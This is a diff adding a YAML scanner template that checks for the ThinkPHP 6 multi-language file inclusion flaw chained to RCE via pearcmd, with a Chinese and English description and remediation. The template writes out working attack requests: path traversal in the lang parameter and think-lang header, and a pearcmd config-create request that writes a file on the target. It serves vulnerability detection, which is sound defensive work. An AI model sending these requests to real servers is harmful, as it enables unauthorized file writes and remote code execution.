@@ -1,0 +1,85 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-ys-thinkphp-multilang-rce
+CVEId: "CNVD-2022-86535"
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /?lang=../../../../../usr/local/php/pearcmd
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: 'lang 参数目录穿越包含 pearcmd，开启多语言功能时触发文件包含'
+    ExecuteCondition: ''
+  - Method: GET
+    Url: /
+    Headers: "think-lang: ../../../../../usr/local/php/pearcmd"
+    PostData: ''
+    AdditionalParams: ''
+    Remark: 'think-lang 请求头等价触发，验证多语言开启且可被头控制'
+    ExecuteCondition: ''
+  - Method: GET
+    Url: /?+config-create+/&lang=../../../../../../../../../../../usr/local/lib/php/pearcmd&/safedog()+7381926.log
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: '借助 pearcmd config-create 写入探测文件，配合日志包含实现 RCE'
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 0
+    Target: header
+    Condition: contains
+    Content: think_lang=..%2F..%2F..%2F..%2F
+    Logic: 'or'
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 2
+    Target: body
+    Condition: contains
+    Content: CONFIGURATION
+    Logic: 'and'
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 2
+    Target: body
+    Condition: contains
+    Content: Successfully created
+    Logic: 'and'
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: 'CWE-94'
+CvssScore: '8.8'
+Fingerprint: ''
+Lang: [php]
+Tags: [rce]
+TagStatus: auto
+TagSource: auto
+CvssVector: ''
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: ThinkPHP 多语言开启导致的文件包含 RCE（pearcmd 利用链）
+    Description: |
+      ThinkPHP 6 开启多语言功能时，lang 参数/请求头未严格过滤即可目录穿越包含任意 PHP 文件；配合 pearcmd 的 config-create 功能可写入文件并包含执行，实现远程命令执行。
+      判定依据（三步）：① lang 穿越请求的 Set-Cookie 出现 think_lang=..%2F.. 证明包含生效；③ pearcmd 写文件请求响应同时含 CONFIGURATION 与 Successfully created 证明代码执行。任一命中即判漏洞（or 兜底）。
+      已知边界：需目标开启多语言（think-lang 可用）且环境存在 pearcmd（pear 安装的 PHP）；Windows 或未安装 pear 的环境不适用。
+    Solution: |
+      关闭多语言功能或升级 ThinkPHP 至官方修复版本；过滤 lang 参数中的目录穿越字符；生产环境移除 pearcmd。
+    AffectedProducts: ThinkPHP 6.x（开启多语言）
+  en:
+    Name: ThinkPHP Multi-language File Inclusion RCE (pearcmd chain)
+    Description: |
+      When multi-language is enabled in ThinkPHP 6, the lang parameter/header allows path traversal to include arbitrary PHP files; combined with pearcmd config-create this yields RCE.
+      Detection (3 steps): (1) Set-Cookie think_lang=..%2F.. proves inclusion; (3) pearcmd write request response containing both CONFIGURATION and Successfully created proves code execution. Either hit flags the vuln (or fallback).
+      Limits: requires multi-language enabled and pearcmd present (pear-installed PHP); not applicable on Windows or without pear.
+    Solution: |
+      Disable multi-language or upgrade ThinkPHP; filter traversal chars in lang; remove pearcmd in production.
+    AffectedProducts: ThinkPHP 6.x (multi-language enabled)
